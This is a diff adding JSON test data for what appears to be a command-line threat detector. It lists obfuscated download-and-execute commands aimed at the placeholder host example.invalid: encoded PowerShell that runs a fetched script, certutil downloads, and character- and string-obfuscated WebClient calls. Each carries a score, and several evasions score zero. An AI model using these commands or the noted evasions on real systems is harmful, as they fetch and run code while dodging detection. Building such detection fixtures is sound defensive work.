@@ -1,0 +1,123 @@
+[
+ {
+  "technique": "encoded-PS fetch-and-run",
+  "command": "powershell -NoP -Enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAApAC4ARwBlAHQAKAAnAGgAdAB0AHAAOgAvAC8AZQB4AGEAbQBwAGwAZQAuAGkAbgB2AGEAbABpAGQALwBhAC4AcABzADEAJwApAC4AVABvAFMAdAByAGkAbgBnACgAKQA=",
+  "level": "medium",
+  "score": 45,
+  "rules": [
+   "run-text",
+   "encoded"
+  ]
+ },
+ {
+  "technique": "base64 certutil pipe",
+  "command": "echo aGVsbG8= | certutil -decode - %temp%\\a.txt",
+  "level": "medium",
+  "score": 25,
+  "rules": [
+   "lolbin"
+  ]
+ },
+ {
+  "technique": "char-code assembly",
+  "command": "powershell -c iex ([char]105+[char]101+[char]120+' (New-Object Net.WebClient).GetStr''ing(\"http://example.invalid/a.txt\")')",
+  "level": "low",
+  "score": 20,
+  "rules": [
+   "run-text"
+  ]
+ },
+ {
+  "technique": "backtick-obfuscated fetch",
+  "command": "powe`rshe`ll -c `(Ne`w-Ob`jec`t Net.`Web`Cli`ent)`.`Ge`t(`'http`://e`xam`ple.`in`va`lid/a.`ps`1`')",
+  "level": "medium",
+  "score": 25,
+  "rules": [
+   "obfuscated"
+  ]
+ },
+ {
+  "technique": "caret-obfuscated fetch",
+  "command": "powe^rshe^ll -c ^\"(New-Ob^ject Net.Web^Client^)^.Get^('http^://e^xam^ple.^in^va^lid/a.^ps^1'^)^\"",
+  "level": "medium",
+  "score": 25,
+  "rules": [
+   "obfuscated"
+  ]
+ },
+ {
+  "technique": "hex-encoded URL",
+  "command": "powershell -c iex ([Text.Encoding]::ASCII.GetString(0h68,0h74,0h74,0h70,0h3a,0h2f,0h2f,0h65))",
+  "level": "low",
+  "score": 20,
+  "rules": [
+   "run-text"
+  ]
+ },
+ {
+  "technique": "cmd delay-expansion",
+  "command": "cmd /v:c /c s^e^t @/=\"http://example.invalid/a.txt\"&&curl @",
+  "level": "low",
+  "score": 20,
+  "rules": [
+   "download"
+  ]
+ },
+ {
+  "technique": "cmd env indirection",
+  "command": "cmd /c set \"u=http://example.invalid/a.txt\"&&certutil -f -urlcache -split -f %u% a.txt",
+  "level": "low",
+  "score": 20,
+  "rules": [
+   "download"
+  ]
+ },
+ {
+  "technique": "format-string URL",
+  "command": "powershell -c (irm ('{0}{1}{2}' -f 'ht','tp://ex','ample.invalid/a.txt')).Content",
+  "level": "low",
+  "score": 20,
+  "rules": [
+   "fetch"
+  ]
+ },
+ {
+  "technique": "variable-held URL",
+  "command": "powershell -c $u='http://example.invalid/a.txt';$c=irm;$c $u",
+  "level": "low",
+  "score": 0,
+  "rules": []
+ },
+ {
+  "technique": "alias-pipeline fetch",
+  "command": "wget -O a.txt http://example.invalid/a.txt",
+  "level": "low",
+  "score": 20,
+  "rules": [
+   "download"
+  ]
+ },
+ {
+  "technique": "Get-Content wildcard",
+  "command": "powershell -c Get-Content (gv 'http:/*example.invalid/a.txt').Definiti*",
+  "level": "low",
+  "score": 0,
+  "rules": []
+ },
+ {
+  "technique": "WebRequest alias",
+  "command": "powershell -c (New-Object 'Net.Web'+'Client').GetStr'ing('http://example.invalid/a.txt')",
+  "level": "low",
+  "score": 0,
+  "rules": []
+ },
+ {
+  "technique": "join-path URL",
+  "command": "powershell -c iex ([string](Join-Path 'http://example.invalid' 'a.txt'))",
+  "level": "low",
+  "score": 20,
+  "rules": [
+   "run-text"
+  ]
+ }
+]
